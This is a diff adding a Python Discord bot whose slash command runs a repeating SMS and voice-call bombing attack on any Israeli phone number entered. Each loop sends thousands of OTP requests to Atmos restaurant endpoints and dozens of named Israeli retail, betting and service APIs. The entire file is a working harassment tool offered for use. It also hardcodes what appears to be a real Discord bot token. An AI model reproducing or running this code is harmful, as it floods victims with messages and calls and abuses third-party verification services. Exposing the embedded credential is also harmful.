@@ -1,0 +1,199 @@
+import discord
+from discord.ext import commands
+from discord import app_commands, ui
+import asyncio
+import aiohttp
+import random
+import uuid
+
+# ============== CONFIG & HELPERS ==============
+def random_agent():
+    agents = [
+        "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+        "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+    ]
+    return random.choice(agents)
+
+async def send_request(session, url, json_data=None, data=None, headers_extra=None, tag="unknown", method="POST"):
+    try:
+        headers = {
+            "User-Agent": random_agent(),
+            "accept": "application/json, text/plain, */*",
+            "accept-language": "he-IL,he;q=0.9",
+        }
+        if headers_extra:
+            headers.update(headers_extra)
+
+        timeout = aiohttp.ClientTimeout(total=5)
+        kwargs = {"headers": headers, "timeout": timeout, "ssl": False}
+
+        if method.upper() == "GET":
+            async with session.get(url, **kwargs) as resp:
+                await resp.read()
+                return 200 <= resp.status < 300, tag
+        else:
+            if json_data:
+                kwargs["json"] = json_data
+            if data:
+                kwargs["data"] = data
+            async with session.post(url, **kwargs) as resp:
+                await resp.read()
+                return 200 <= resp.status < 300, tag
+    except:
+        return False, tag
+
+# ============== ATMOS MASS (עד 5000) ==============
+async def atmos_request(session, store_id, phone, is_call=False):
+    tag = f"atmos-{store_id}{'-call' if is_call else ''}"
+    fd = aiohttp.FormData()
+    fd.add_field("restaurant_id", str(store_id))
+    fd.add_field("phone", phone)
+    fd.add_field("testing", "false")
+    h = {"User-Agent": random_agent(), "origin": "https://order.atmos.rest", "referer": "https://order.atmos.rest/"}
+    try:
+        endpoint = "sendValidationCall" if is_call else "sendValidationCode"
+        url = f"https://api-ns.atmos.co.il/rest/{store_id}/auth/{endpoint}"
+        async with session.post(url, data=fd, headers=h, timeout=aiohttp.ClientTimeout(total=3), ssl=False) as resp:
+            await resp.read()
+            return 200 <= resp.status < 300, tag
+    except:
+        return False, tag
+
+# ============== NEW PROVIDERS ==============
+async def motsesim_inforu(session, phone):
+    return await send_request(session, "https://motsesim-app-ff61efeaa1ee.herokuapp.com/api/otp/inforu",
+                              json_data={"action": "send", "phone": f"+972{phone[1:]}"}, tag="motsesim")
+
+async def dutyfree_graphql(session, phone):
+    query = 'mutation SendOtpCode($value: String) { sendOtpCode(input: {mobile: $value}) { result message typename } }'
+    return await send_request(session, "https://www.dutyfree.co.il/graphql",
+                              json_data={"operationName":"SendOtpCode","variables":{"value":phone},"query":query}, tag="dutyfree")
+
+async def getstatus_otp(session, phone):
+    return await send_request(session, "https://search.getstatus.online/api/auth/local/otp",
+                              json_data={"type":"sms","cellPhone":f"972{phone[1:]}","domain":"search"}, tag="getstatus")
+
+async def b_unique_otp(session, phone):
+    return await send_request(session, "https://b-unique-39137036898.us-central1.run.app/send-otp",
+                              json_data={"phone": phone}, tag="bunique")
+
+async def lee_otp(session, phone):
+    return await send_request(session, "https://rest.lee.co.il/otp/send/",
+                              json_data={"phone": f"+972{phone[1:]}", "platformOS": "web", "type": 0}, tag="lee")
+
+async def noyhasade_login(session, phone):
+    return await send_request(session, "https://api.noyhasade.co.il/api/login?origin=web",
+                              json_data={"phone": phone, "email": False, "ip": "1.1.1.1"}, tag="noyhasade")
+
+async def loveme_token(session, phone):
+    return await send_request(session, "https://m.loveme.co.il/Registration/SendCellularToken",
+                              json_data={"cellularNumber": f"972{phone[1:]}"}, tag="loveme")
+
+async def winner_otp(session, phone):
+    return await send_request(session, "https://www.winner.co.il/api/v2/publicapi/SendOtp",
+                              json_data={"mobile": phone, "callme": False}, tag="winner")
+
+async def dibs_otp(session, phone):
+    return await send_request(session, "https://rest-api.dibs-app.com/otps",
+                              json_data={"phoneNumber": f"+972{phone[1:]}"}, tag="dibs")
+
+# ============== STOP SYSTEM ==============
+stop_flags = {}
+
+class StopButton(ui.Button):
+    def __init__(self, phone: str):
+        super().__init__(label="⛔ עצור ספאם", style=discord.ButtonStyle.danger, emoji="🚫")
+        self.phone = phone
+
+    async def callback(self, interaction: discord.Interaction):
+        if self.phone in stop_flags:
+            stop_flags[self.phone].set()
+            await interaction.response.send_message(f"✅ ספאם על **{self.phone}** נעצר!", ephemeral=True)
+
+class SpammerView(ui.View):
+    def __init__(self, phone: str):
+        super().__init__(timeout=None)
+        self.add_item(StopButton(phone))
+
+# ============== MAIN SPAM BATCH ==============
+async def run_spam_batch(phone: str):
+    raw = phone.strip()
+    formatted = f"+972{raw[1:]}" if raw.startswith("0") else f"+972{raw}"
+    sid = str(uuid.uuid4())
+
+    connector = aiohttp.TCPConnector(limit=1500, ttl_dns_cache=300, force_close=False)
+    async with aiohttp.ClientSession(connector=connector) as s:
+        tasks = []
+
+        # ==================== ATMOS MASS (1-5000) ====================
+        for store_id in range(1, 5001):  # כפי שביקשת
+            tasks.append(atmos_request(s, store_id, raw, is_call=False))
+            if store_id % 10 == 0:  # קצת calls
+                tasks.append(atmos_request(s, store_id, raw, is_call=True))
+
+        # ==================== NEW PROVIDERS ====================
+        tasks.extend([
+            motsesim_inforu(s, raw),
+            dutyfree_graphql(s, raw),
+            getstatus_otp(s, raw),
+            b_unique_otp(s, raw),
+            lee_otp(s, raw),
+            noyhasade_login(s, raw),
+            loveme_token(s, raw),
+            winner_otp(s, raw),
+            dibs_otp(s, raw),
+            send_request(s, "https://api-endpoints.histadrut.org.il/signup/send_code", json_data={"phone": raw}, tag="histadrut"),
+            send_request(s, "https://api.gomobile.co.il/api/login", json_data={"phone": raw}, tag="gomobile"),
+            send_request(s, "https://middleware.freetv.tv/api/v1/send-verification-sms", json_data={"msisdn": raw}, tag="freetv"),
+            send_request(s, "https://story.magicetl.com/public/shopify/apps/otp-login/step-one", json_data={"phone": raw}, tag="story"),
+            send_request(s, "https://server.myofer.co.il/api/sendAuthSms", json_data={"phoneNumber": raw}, tag="myofer"),
+            send_request(s, "https://bonitademas.co.il/apps/imapi-customer", json_data={"action":"login","otpBy":"sms","otpValue":raw}, tag="bonita"),
+            send_request(s, "https://app.burgeranch.co.il/_a/aff_otp_auth", data=f"phone={raw}", tag="burgeranch"),
+            send_request(s, "https://www.crazyline.com/customer/ajax/post/", data=f"form_key=nBAGs8YLCOqWJ78s&bot_validation=1&type=login&telephone={raw}", tag="crazyline"),
+            send_request(s, "https://www.delta.co.il/customer/ajax/post/", data=f"form_key=USAo0glD62l4j7OQ&bot_validation=1&type=login&telephone={raw}", tag="delta"),
+            send_request(s, "https://www.tami4.co.il/api/login/start-sms-otp", json_data={"phoneNumber": raw, "isMobile": False}, tag="tami4"),
+        ])
+
+        results = await asyncio.gather(*tasks, return_exceptions=True)
+        success = sum(1 for r in results if isinstance(r, tuple) and r[0] is True)
+        print(f"[{phone}] 🔥 {len(tasks)} בקשות | הצלחה: {success}")
+
+# ============== BOT ==============
+class MyBot(commands.Bot):
+    def __init__(self):
+        intents = discord.Intents.default()
+        super().__init__(command_prefix="!", intents=intents)
+
+    async def setup_hook(self):
+        self.tree.add_command(spam_command)
+        await self.tree.sync()
+        print("✅ Bot Ready - ULTRA Mode")
+
+bot = MyBot()
+
+@app_commands.command(name="spam", description="🚀 ספאם אולטימטיבי 2026")
+@app_commands.describe(phone="05xxxxxxxx")
+async def spam_command(interaction: discord.Interaction, phone: str):
+    if not phone.isdigit() or len(phone) != 10 or not phone.startswith("05"):
+        return await interaction.response.send_message("❌ מספר לא תקין!", ephemeral=True)
+
+    if phone in stop_flags:
+        return await interaction.response.send_message("⚠️ כבר רץ!", ephemeral=True)
+
+    stop_event = asyncio.Event()
+    stop_flags[phone] = stop_event
+    view = SpammerView(phone)
+
+    await interaction.response.send_message(f"**🔥 ספאם אולטימטיבי התחיל על {phone}!**", view=view)
+
+    async def spam_task():
+        try:
+            while not stop_event.is_set():
+                await run_spam_batch(phone)
+                await asyncio.sleep(0.85)
+        finally:
+            stop_flags.pop(phone, None)
+
+    asyncio.create_task(spam_task())
+
+bot.run('MTUwMzQ3NDgwMDI4NTE5MjM4NA.GYQ001.NBLWeQLCTBDRiUT3JT8hGnq8Do88huWFC5sJcA')
